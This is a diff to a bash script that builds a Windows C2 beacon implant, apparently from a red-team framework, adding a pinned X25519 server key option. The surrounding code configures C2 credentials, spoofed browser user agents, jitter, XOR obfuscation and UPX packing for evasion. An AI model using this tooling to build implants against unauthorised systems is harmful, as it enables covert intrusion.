@@ -14,6 +14,7 @@ C2_USER=""
 C2_PASS=""
 C2_PORT=4444
 AES_KEY=""
+LB2_SERVER_PUBKEY_HEX="${LAZYOWN_BEACON_SERVER_PUBKEY:-}"
 USER_AGENT="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
 USER_AGENT1="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
 USER_AGENT2="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -56,6 +57,7 @@ show_help() {
     echo "  --c2-pass PASS            C2 password (default: $C2_PASS)"
     echo "  --c2-port PORT            Puerto del C2 (por defecto: $C2_PORT)"
     echo "  --aes-key HEX             Clave AES (por defecto: $AES_KEY)"
+    echo "  --server-pubkey HEX       Clave pública X25519 pineada del servidor LB2 (64 hex)"
     echo "  --user-agent UA           User-Agent principal"
     echo "  --user-agent1 UA          User-Agent 1"
     echo "  --user-agent2 UA          User-Agent 2"
@@ -104,6 +106,10 @@ while [[ $# -gt 0 ]]; do
             ;;
         --aes-key)
             AES_KEY="$2"
+            shift 2
+            ;;
+        --server-pubkey)
+            LB2_SERVER_PUBKEY_HEX="$2"
             shift 2
             ;;
         --user-agent)
@@ -289,7 +295,15 @@ upx:
 	upx --best --ultra-brute $OUTPUT
 EOF
 
-env C2_HOST="$C2_HOST" C2_PASS="$C2_PASS" C2_PORT="$C2_PORT" C2_USER="$C2_USER" CLIENT_ID="$CLIENT_ID" MALEABLE="$MALEABLE" MAX_JITTER="$MAX_JITTER" MAX_SIZE="$MAX_SIZE" MIN_JITTER="$MIN_JITTER" OBF_PROC_BYTES="$OBF_PROC_BYTES" OBF_UA_BYTES="$OBF_UA_BYTES" SLEEP_BASE="$SLEEP_BASE" TIMEOUT="$TIMEOUT" URL="$URL" USER_AGENT="$USER_AGENT" USER_AGENT1="$USER_AGENT1" USER_AGENT2="$USER_AGENT2" USER_AGENT3="$USER_AGENT3" XOR_KEY_HEX="$XOR_KEY_HEX" python3 render_template.py templates/beacon.c.in beacon.c
+if [[ -n "$LB2_SERVER_PUBKEY_HEX" && ! "$LB2_SERVER_PUBKEY_HEX" =~ ^[0-9a-fA-F]{64}$ ]]; then
+    echo "[!] --server-pubkey must be exactly 64 hex characters (X25519 public key)" >&2
+    exit 1
+fi
+if [[ -z "$LB2_SERVER_PUBKEY_HEX" ]]; then
+    echo "[!] WARNING: no pinned LB2 server public key configured; beacon will fail closed until --server-pubkey is provided" >&2
+fi
+
+env C2_HOST="$C2_HOST" C2_PASS="$C2_PASS" C2_PORT="$C2_PORT" C2_USER="$C2_USER" CLIENT_ID="$CLIENT_ID" LB2_SERVER_PUBKEY_HEX="$LB2_SERVER_PUBKEY_HEX" MALEABLE="$MALEABLE" MAX_JITTER="$MAX_JITTER" MAX_SIZE="$MAX_SIZE" MIN_JITTER="$MIN_JITTER" OBF_PROC_BYTES="$OBF_PROC_BYTES" OBF_UA_BYTES="$OBF_UA_BYTES" SLEEP_BASE="$SLEEP_BASE" TIMEOUT="$TIMEOUT" URL="$URL" USER_AGENT="$USER_AGENT" USER_AGENT1="$USER_AGENT1" USER_AGENT2="$USER_AGENT2" USER_AGENT3="$USER_AGENT3" XOR_KEY_HEX="$XOR_KEY_HEX" python3 render_template.py templates/beacon.c.in beacon.c
 
 echo "[+] Generated beacon.c"
 make windows
